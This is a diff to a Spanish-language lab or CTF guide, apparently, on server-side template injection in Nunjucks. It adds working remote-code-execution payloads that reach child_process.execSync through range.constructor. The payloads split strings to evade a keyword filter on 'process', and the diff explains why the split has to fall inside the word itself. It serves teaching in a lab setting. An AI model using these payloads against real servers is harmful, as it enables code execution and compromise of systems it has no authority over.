@@ -38,8 +38,11 @@ El servidor renderiza tu plantilla con **Nunjucks** (`env.renderString(template,
    ```
 4. RCE completo (solo en tu laboratorio):
    ```
-   {{ range.constructor("return global['pro'+'cess'].binding('spawn_sync')")() }}
-   {{ range.constructor("const p=global['pro'+'cess'];return p['main'+'Module']['req'+'uire']('child'+'_process')['exec'+'Sync']('id').toString()")() }}
+   {{ range.constructor("const p=global['pro'+'cess'];return p['main'+'Module']['req'+'uire']('child_pro'+'cess')['exec'+'Sync']('id').toString()")() }}
+   {{ range.constructor("return global['pro'+'cess'].getBuiltinModule('child_pro'+'cess')['exec'+'Sync']('id').toString()")() }}
+   ```
+   Ojo: `'child'+'_process'` **no** sirve. El texto `_process` contiene la palabra prohibida `process`. Hay que partir la palabra misma: `'child_pro'+'cess'`.
+   ```
    ```
 
 </details>
